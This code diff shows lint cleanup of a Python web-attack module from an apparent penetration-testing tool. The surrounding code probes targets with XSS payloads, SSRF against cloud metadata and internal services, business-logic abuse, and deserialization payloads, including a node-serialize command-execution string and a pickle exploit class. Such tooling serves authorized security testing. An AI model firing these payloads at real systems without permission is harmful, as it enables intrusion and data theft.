@@ -7,14 +7,13 @@ Covers: SQL Injection, XSS, SSRF, Deserialization, Business Logic
 """
 
 import subprocess
+from modules import safe_exec
 import shlex
-import json
 import os
 import re
-import sys
 import time
 import urllib.parse
-from typing import Optional, Dict, Any, List, Tuple
+from typing import Optional, Dict, Any, List
 
 
 class WebAdvanced:
@@ -40,13 +39,7 @@ class WebAdvanced:
     def run_command(self, cmd: str, timeout: int = 30) -> str:
         """Execute a system command and return output as string."""
         try:
-            result = subprocess.run(
-                cmd,
-                shell=True,
-                capture_output=True,
-                text=True,
-                timeout=timeout,
-            )
+            result = safe_exec.completed_pipe(cmd, timeout=timeout)
             output = result.stdout + result.stderr
             return output.strip()
         except subprocess.TimeoutExpired:
@@ -604,10 +597,10 @@ class WebAdvanced:
                 output = self.run_command(cmd, timeout=10)
                 results.append(f"[{i}] Fragment: {payload}")
                 if output:
-                    results.append(f"  [!] Potential DOM sink found:")
+                    results.append("  [!] Potential DOM sink found:")
                     results.append(f"      {output[:200]}")
                 else:
-                    results.append(f"  -> No visible DOM sink")
+                    results.append("  -> No visible DOM sink")
             final = "\n".join(results)
             self._log_action("xss_dom_based", target, final)
             return final
@@ -646,7 +639,7 @@ class WebAdvanced:
                 if count and count != "0":
                     results.append(f"  [!] Possible filter bypass ({count} matches)")
                 else:
-                    results.append(f"  -> Filtered/blocked")
+                    results.append("  -> Filtered/blocked")
             final = "\n".join(results)
             self._log_action("xss_filter_bypass", target, final)
             return final
@@ -719,9 +712,9 @@ class WebAdvanced:
                 output = self.run_command(cmd, timeout=10)
                 results.append(f"[{i}] Polyglot: {payload[:50]}...")
                 if output and "alert" in output.lower():
-                    results.append(f"  [!] Payload reflected in response")
+                    results.append("  [!] Payload reflected in response")
                 else:
-                    results.append(f"  -> Not reflected")
+                    results.append("  -> Not reflected")
             final = "\n".join(results)
             self._log_action("xss_polyglot", target, final)
             return final
@@ -764,7 +757,7 @@ class WebAdvanced:
                 if count and count != "0":
                     results.append(f"  [!] Event handler reflected ({count} occurrences)")
                 else:
-                    results.append(f"  -> Not reflected")
+                    results.append("  -> Not reflected")
             final = "\n".join(results)
             self._log_action("xss_event_handler", target, final)
             return final
@@ -798,7 +791,7 @@ class WebAdvanced:
                 if count and count != "0":
                     results.append(f"  [!] SVG payload reflected ({count})")
                 else:
-                    results.append(f"  -> Not reflected")
+                    results.append("  -> Not reflected")
             final = "\n".join(results)
             self._log_action("xss_svg_injection", target, final)
             return final
@@ -832,7 +825,7 @@ class WebAdvanced:
                 if count and count != "0":
                     results.append(f"  [!] Mutation payload survived ({count})")
                 else:
-                    results.append(f"  -> Sanitized/filtered")
+                    results.append("  -> Sanitized/filtered")
             final = "\n".join(results)
             self._log_action("xss_mutation_xss", target, final)
             return final
@@ -924,9 +917,9 @@ class WebAdvanced:
                     size = lines[-1]
                     results.append(f"  -> HTTP {status} | Size: {size}")
                     if status == "200" or int(size or 0) > 500:
-                        results.append(f"  [!] Possible SSRF - server responded to internal URL")
+                        results.append("  [!] Possible SSRF - server responded to internal URL")
                 else:
-                    results.append(f"  -> Response received")
+                    results.append("  -> Response received")
             final = "\n".join(results)
             self._log_action("ssrf_basic_detection", target, final)
             return final
@@ -965,7 +958,7 @@ class WebAdvanced:
                 if status in ("200", "400", "401") and body:
                     results.append(f"  [!] Possible metadata access! Response: {body[:200]}")
                 else:
-                    results.append(f"  -> No access")
+                    results.append("  -> No access")
             final = "\n".join(results)
             self._log_action("ssrf_cloud_metadata", target, final)
             return final
@@ -1031,10 +1024,10 @@ class WebAdvanced:
                 output = self.run_command(cmd, timeout=10)
                 results.append(f"[*] {description}: {file_path}")
                 if output and len(output) > 10 and "error" not in output.lower():
-                    results.append(f"  [!] File content potentially leaked:")
+                    results.append("  [!] File content potentially leaked:")
                     results.append(f"      {output[:300]}")
                 else:
-                    results.append(f"  -> Access denied or not vulnerable")
+                    results.append("  -> Access denied or not vulnerable")
             final = "\n".join(results)
             self._log_action("ssrf_file_read", target, final)
             return final
@@ -1154,7 +1147,7 @@ class WebAdvanced:
                 results.append(f"[{i}] Bypass: {payload}")
                 results.append(f"  -> HTTP {status}")
                 if status in ("200", "301", "302"):
-                    results.append(f"  [!] Bypass may be successful!")
+                    results.append("  [!] Bypass may be successful!")
             final = "\n".join(results)
             self._log_action("ssrf_bypass_filter", target, final)
             return final
@@ -1188,9 +1181,9 @@ class WebAdvanced:
                 if output and len(output) > 5:
                     results.append(f"  [!] Response received ({len(output)} bytes)")
                     if "redis_version" in output.lower():
-                        results.append(f"  [!] Redis info leaked!")
+                        results.append("  [!] Redis info leaked!")
                 else:
-                    results.append(f"  -> No response or connection refused")
+                    results.append("  -> No response or connection refused")
             final = "\n".join(results)
             self._log_action("ssrf_protocol_smuggling", target, final)
             return final
@@ -1231,7 +1224,7 @@ class WebAdvanced:
                 results.append(f"  -> Final URL: {final_url}")
                 results.append(f"  -> Status: {status}")
                 if "127.0.0.1" in final_url or "localhost" in final_url:
-                    results.append(f"  [!] Redirect chain leads to internal host!")
+                    results.append("  [!] Redirect chain leads to internal host!")
             final = "\n".join(results)
             self._log_action("ssrf_redirect_chain", target, final)
             return final
@@ -1245,8 +1238,8 @@ class WebAdvanced:
             if not url:
                 url = self._build_target_url(target, "/")
             common_ports = [21, 22, 25, 53, 80, 110, 111, 135, 139, 143, 443,
-                           445, 993, 995, 1433, 1521, 2049, 3306, 3389, 5432,
-                           5900, 6379, 8080, 8443, 8888, 9090, 27017]
+                            445, 993, 995, 1433, 1521, 2049, 3306, 3389, 5432,
+                            5900, 6379, 8080, 8443, 8888, 9090, 27017]
             results = []
             results.append(f"[*] SSRF Port Scan against: {host} via {url}")
             results.append(f"[*] Scanning {len(common_ports)} common ports\n")
@@ -1317,7 +1310,7 @@ class WebAdvanced:
         try:
             if not url:
                 url = self._build_target_url(target, "/")
-            java_payloads = {
+            _ = {
                 "commons-collections": "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hc...",
                 "commons-beanutils": "rO0ABXNyABNqYXZhLmJlYW5zLlByb3BlcnRpZXM...",
                 "spring": "rO0ABXNyAB9vcmcu...springframework...",
@@ -1342,8 +1335,8 @@ class WebAdvanced:
                 status = self.run_command(cmd, timeout=10).strip()
                 results.append(f"  {endpoint} -> HTTP {status}")
                 if status in ("200", "500"):
-                    results.append(f"  [!] May be vulnerable to deserialization!")
-            results.append(f"\n[*] Recommended tools for exploitation:")
+                    results.append("  [!] May be vulnerable to deserialization!")
+            results.append("\n[*] Recommended tools for exploitation:")
             results.append("  - ysoserial (Java gadget chains)")
             results.append("  - JndiExploit (Log4Shell)")
             results.append("  - Burp Suite deserialization scanner")
@@ -1359,7 +1352,9 @@ class WebAdvanced:
             if not url:
                 url = self._build_target_url(target, "/")
             import base64
-            import pickle
+            # pickle is used to BUILD a deserialization-exploit test payload
+            # (the tool feature), never to load untrusted data.
+            import pickle  # nosec B403
 
             class ExploitPayload:
                 def __reduce__(self):
@@ -1456,7 +1451,7 @@ class WebAdvanced:
                         f'-o /dev/null -w "%{{http_code}}" {shlex.quote(test_url)}'
                     )
                     status = self.run_command(cmd, timeout=10).strip()
-                    results.append(f"  {endpoint} (payload {ruby_payloads.index(payload)+1}) -> HTTP {status}")
+                    results.append(f"  {endpoint} (payload {ruby_payloads.index(payload) + 1}) -> HTTP {status}")
             results.append("\n[*] Ruby deserialization gadgets:")
             results.append("  - ERB (Server Side Templates)")
             results.append("  - Gem::Requirement")
@@ -1475,7 +1470,6 @@ class WebAdvanced:
         try:
             if not url:
                 url = self._build_target_url(target, "/")
-            import base64
             node_payloads = {
                 "node-serialize": 'rce":"_$$ND_FUNC$$_function(){require("child_process").exec("id",function(e,r){global.process.stdout.write(r)})}()}',
                 "function": '{"rce":"_$$ND_FUNC$$_function(){require(\'child_process\').execSync(\'id\')}()"}',
@@ -1557,10 +1551,10 @@ class WebAdvanced:
             results.append("Known gadget chains:")
             for chain in lang_info["chains"]:
                 results.append(f"  - {chain}")
-            results.append(f"\nTools:")
+            results.append("\nTools:")
             for tool in lang_info["tools"]:
                 results.append(f"  - {tool}")
-            results.append(f"\nTesting endpoints:")
+            results.append("\nTesting endpoints:")
             for endpoint in lang_info["endpoints"]:
                 test_url = self._build_target_url(target, endpoint)
                 cmd = (
@@ -1594,7 +1588,9 @@ class WebAdvanced:
             results.append(f"[*] Type Confusion Deserialization Test against: {url}\n")
             for item in type_payloads:
                 encoded = urllib.parse.quote(item["payload"])
-                test_url = f"{url}?{param or 'data'}={encoded}" if "?" not in url else f"{url}&{param or 'data'}={encoded}"
+                test_url = f"{url}?{
+                    param or 'data'}={encoded}" if "?" not in url else f"{url}&{
+                    param or 'data'}={encoded}"
                 cmd = (
                     f'{self.tool_paths["curl"]} -s -w "\\n%{{http_code}}" '
                     f'{shlex.quote(test_url)}'
@@ -1605,7 +1601,7 @@ class WebAdvanced:
                 body = "\n".join(lines[:-1])
                 results.append(f"  Type: {item['type']} -> HTTP {status}")
                 if "error" in body.lower() or "exception" in body.lower():
-                    results.append(f"    [!] Error indicates type confusion")
+                    results.append("    [!] Error indicates type confusion")
             results.append("\n[*] Type confusion may lead to:")
             results.append("  - Privilege escalation via object injection")
             results.append("  - Bypass security checks")
@@ -1623,7 +1619,7 @@ class WebAdvanced:
             if not url:
                 url = self._build_target_url(target, "/")
             results = []
-            results.append(f"[*] Deserialization Payload Generator")
+            results.append("[*] Deserialization Payload Generator")
             results.append(f"[*] Language: {language} | Gadget: {gadget} | Command: {command}\n")
             payload_map = {
                 "java": {
@@ -1674,7 +1670,9 @@ class WebAdvanced:
             ]
             for test in test_payloads:
                 encoded = urllib.parse.quote(test["payload"])
-                test_url = f"{url}?{param or 'data'}={encoded}" if "?" not in url else f"{url}&{param or 'data'}={encoded}"
+                test_url = f"{url}?{
+                    param or 'data'}={encoded}" if "?" not in url else f"{url}&{
+                    param or 'data'}={encoded}"
                 start_time = time.time()
                 cmd = (
                     f'{self.tool_paths["curl"]} -s -w "\\n%{{time_total}}" '
@@ -1687,7 +1685,7 @@ class WebAdvanced:
                 results.append(f"  {test['name']} test:")
                 results.append(f"    Elapsed: {elapsed:.2f}s | curl time: {time_total}s")
                 if elapsed > 5:
-                    results.append(f"    [!] Slow response may indicate deserialization processing")
+                    results.append("    [!] Slow response may indicate deserialization processing")
             results.append("\n[*] Blind deserialization indicators:")
             results.append("  - Significant response time differences")
             results.append("  - Out-of-band callback received")
@@ -1719,10 +1717,10 @@ class WebAdvanced:
                 f"total={price}",
                 f"unit_price={price}",
                 f"product_price={price}",
-                f"discount=100",
-                f"coupon=FREE",
-                f"quantity=-1",
-                f"quantity=0",
+                "discount=100",
+                "coupon=FREE",
+                "quantity=-1",
+                "quantity=0",
             ]
             for param in manipulation_params:
                 cmd = (
@@ -1734,9 +1732,9 @@ class WebAdvanced:
                 output = self.run_command(cmd, timeout=10)
                 results.append(f"  Param: {param}")
                 if "error" not in output.lower() and "invalid" not in output.lower():
-                    results.append(f"    [!] No error - price manipulation may be possible")
+                    results.append("    [!] No error - price manipulation may be possible")
                 else:
-                    results.append(f"    -> Validation detected")
+                    results.append("    -> Validation detected")
             results.append("\n[*] Also check:")
             results.append("  - Server-side price validation")
             results.append("  - Negative quantity attacks")
@@ -1773,15 +1771,15 @@ class WebAdvanced:
             output = self.run_command(batch_cmd, timeout=30)
             status_codes = output.strip().split("\n")
             success_count = sum(1 for s in status_codes if s.strip() == "200")
-            results.append(f"\nResults:")
+            results.append("\nResults:")
             results.append(f"  Total requests: {threads}")
             results.append(f"  Successful (200): {success_count}")
             results.append(f"  Failed: {threads - success_count}")
             if success_count > 1:
-                results.append(f"\n[!] Race condition may be possible!")
-                results.append(f"    Multiple requests succeeded simultaneously")
+                results.append("\n[!] Race condition may be possible!")
+                results.append("    Multiple requests succeeded simultaneously")
             else:
-                results.append(f"\n  -> No obvious race condition")
+                results.append("\n  -> No obvious race condition")
             results.append("\n[*] Race condition targets:")
             results.append("  - Fund transfers / wallet operations")
             results.append("  - Coupon/discount redemption")
@@ -1824,10 +1822,10 @@ class WebAdvanced:
                 output = self.run_command(cmd, timeout=10)
                 lines = output.strip().split("\n")
                 status = lines[-1] if lines else "N/A"
-                body = "\n".join(lines[:-1])
+                _ = "\n".join(lines[:-1])
                 results.append(f"  {name}: HTTP {status}")
                 if status == "200":
-                    results.append(f"    [!] Access granted - possible authorization bypass!")
+                    results.append("    [!] Access granted - possible authorization bypass!")
             results.append("\n[*] Also test IDOR by modifying:")
             results.append("  - User IDs in URLs (/api/user/1 -> /api/user/2)")
             results.append("  - Resource IDs in parameters")
@@ -1888,9 +1886,9 @@ class WebAdvanced:
                 body = "\n".join(lines[:-1])
                 results.append(f"  {test['name']}: HTTP {status}")
                 if status in ("200", "201"):
-                    results.append(f"    [!] Step may be bypassed!")
+                    results.append("    [!] Step may be bypassed!")
                 if "error" not in body.lower() and status == "200":
-                    results.append(f"    [!] No validation - workflow bypass possible")
+                    results.append("    [!] No validation - workflow bypass possible")
             results.append("\n[*] Common workflow bypasses:")
             results.append("  - Skip email verification")
             results.append("  - Skip payment processing")
@@ -1942,7 +1940,7 @@ class WebAdvanced:
                 body = "\n".join(lines[:-1])
                 results.append(f"  {field}={value}: HTTP {status}")
                 if status in ("200", "201") and "error" not in body.lower():
-                    results.append(f"    [!] Field may be mass-assignable!")
+                    results.append("    [!] Field may be mass-assignable!")
             results.append("\n[*] Also test with JSON payloads:")
             json_payload = '{"username":"test","email":"t@t.com","role":"admin","isAdmin":true}'
             cmd = (
@@ -1979,7 +1977,7 @@ class WebAdvanced:
                 "BlackSentinel Strike - Web Advanced Penetration Test Report",
                 "=" * 70,
                 f"Generated: {time.strftime('%Y-%m-%d %H:%M:%S UTC', time.gmtime())}",
-                f"Module: WebAdvanced",
+                "Module: WebAdvanced",
                 f"Total Tests: {len(self.session_log)}",
                 "=" * 70,
                 "",
@@ -2059,7 +2057,7 @@ class WebAdvanced:
         try:
             results = []
             results.append(f"[*] Information Disclosure Scan against: {target}")
-            url = self._build_target_url(target)
+            self._build_target_url(target)
             sensitive_files = [
                 "/.env", "/.git/config", "/.git/HEAD",
                 "/wp-config.php.bak", "/config.php.bak",
